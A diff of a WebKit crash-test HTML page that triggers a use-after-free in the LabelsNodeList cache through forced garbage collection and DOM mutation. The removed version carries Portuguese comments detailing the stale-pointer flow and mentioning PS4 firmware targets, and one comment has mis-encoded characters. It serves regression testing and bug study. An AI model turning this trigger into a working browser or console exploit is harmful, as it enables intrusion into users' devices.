@@ -1,104 +1,55 @@
 <!DOCTYPE html>
 <html>
-<head>
-<title>labels-list-destroyed-after-label-collected-crash</title>
-</head>
 <body>
-<p>Test: use-after-free in Document::invalidateNodeListAndCollectionCaches via LabelsNodeList WeakPtr — commit ebc83b8</p>
-<pre id="log"></pre>
 <script>
-// gc() extraído de WebKit/LayoutTests/resources/gc.js
-// Funciona na maioria dos alvos sem GCController (PS4 FW 14.x)
+
 function gc() {
     function gcRec(n) {
         if (n < 1)
             return {};
-        var temp = { i: "ab" + i + (i / 100000) };
+        var temp = {i: "ab" + i + (i / 100000)};
         temp += "foo";
         gcRec(n - 1);
     }
+
     for (var i = 0; i < 10000; i++)
         gcRec(10);
 }
 
-function log(msg) {
-    document.getElementById('log').textContent += msg + '\n';
-}
+let survivor, child, list;
+let result = 'PASS if no crash.';
 
-// ---------------------------------------------------------------------------
-// Fluxo da vulnerabilidade (commit ebc83b8):
-//
-// 1. input.labels[0] → CollectionIndexCache::nodeAt() chama willValidateIndexCache()
-//    → LabelsNodeList é registrado em Document::m_listsInvalidatedAtDocument
-//    → m_current é setado via WeakPtr para o elemento <label>
-//    → hasValidCache() = true
-//
-// 2. gc() → JS wrapper do <label> coletado (nenhuma variável JS o referencia)
-//    → WeakPtr m_current se anula automaticamente
-//    → hasValidCache() = m_current || m_nodeCountValid || m_listValid
-//                       = false  || false            || false
-//                       = FALSE
-//    → Nenhuma mutação DOM ocorreu; LabelsNodeList ainda está registrado.
-//
-// 3. secondaryDocument.body.innerHTML = '' → mutação DOM
-//    → Document::invalidateNodeListAndCollectionCaches()
-//    → CachedLiveNodeList::invalidateCacheForDocument() chamado
-//    → hasValidCache() == false → RETORNO ANTECIPADO (sem unregister!)
-//    → LabelsNodeList permanece em m_listsInvalidatedAtDocument (ponteiro stale)
-//
-// 4. input = null + gc() → wrapper do input coletado
-//    → HTMLInputElement destruído → NodeListsNodeData destruído
-//    → LabelsNodeList refcount → 0 → destrutor executado
-//    → destrutor checa hasValidCache() == false → pula deregistration
-//    → ponteiro bruto LiveNodeList* permanece no registry após o free
-//
-// 5. Nova mutação DOM → invalidateNodeListAndCollectionCaches()
-//    → acessa LabelsNodeList já liberado → USE-AFTER-FREE → crash
-// ---------------------------------------------------------------------------
+(function setup() {
+    let secondaryDocument = document.implementation.createHTMLDocument();
 
-var secondaryDocument = document.implementation.createHTMLDocument('');
-secondaryDocument.body.innerHTML = '<input id="i"><label for="i">label</label>';
-var input = secondaryDocument.getElementById('i');
+    secondaryDocument.body.innerHTML =
+        '<input id="i"><label for="i"></label>';
 
-// [1] Priming: acessa labels[0] sem salvar resultado.
-// Após esta linha nenhuma variável JS referencia o <label> ou o NodeList.
-input.labels[0];
+    list = secondaryDocument.getElementById('i').labels;
 
-log('[1] labels[0] acessado — LabelsNodeList registrado, m_current primed com WeakPtr');
+    if (!list[0])
+        result = 'FAIL: expected the labels list to find the <label>.';
 
-// [2] GC #1: coletaa JS wrapper do <label> (inalcançável de raízes JS).
-// Se m_current é WeakPtr a nível JSC, se anula aqui.
-// hasValidCache() passa a false sem nenhuma mutação DOM.
-gc();
+    survivor = secondaryDocument.createElement('div');
+    child = secondaryDocument.createElement('span');
+})();
+
+// Fase 1: tentar coletar o label mantendo a lista viva.
+for (var n = 0; n < 10; n++)
     gc();
-    
-gc();
-log('[2] gc() #1 — tentativa de nulificar m_current');
 
-// [3] Mutação DOM com hasValidCache() == false.
-// invalidateCacheForDocument() retorna cedo — sem deregistration.
-// Remove input (e label) do DOM para permitir coleta do C++ object no próximo gc().
-secondaryDocument.body.innerHTML = '';
-input = null;
+// Fase 2: liberar a lista.
+list = null;
 
-log('[3] body.innerHTML = "" — input removido do DOM, referência JS dropada');
-
-// [4] GC #2: input C++ object destruído (sem refs C++ ou JS).
-// NodeListsNodeData destruído → LabelsNodeList refcount → 0 → destrutor.
-// Destrutor: hasValidCache() == false → pula unregisterNodeListForInvalidation.
-// Ponteiro bruto LabelsNodeList* permanece em m_listsInvalidatedAtDocument após free.
-gc();
-    
-gc();
+// Fase 3: tentar coletar a LabelsNodeList.
+for (var n = 0; n < 10; n++)
     gc();
-    gc();
-log('[4] gc() #2 — LabelsNodeList destruído sem deregistration (ponteiro stale no registry)');
 
-// [5] Nova mutação DOM → Document::invalidateNodeListAndCollectionCaches()
-// caminha m_listsInvalidatedAtDocument e dereferencia o ponteiro liberado → UAF.
-secondaryDocument.body.appendChild(secondaryDocument.createElement('div'));
+// Fase 4: provocar a invalida��o do documento secund�rio.
+survivor.appendChild(child);
 
-log('[5] PASSOU: sem crash (bug não ativado ou já corrigido neste firmware)');
+document.body.textContent = result;
+
 </script>
 </body>
 </html>
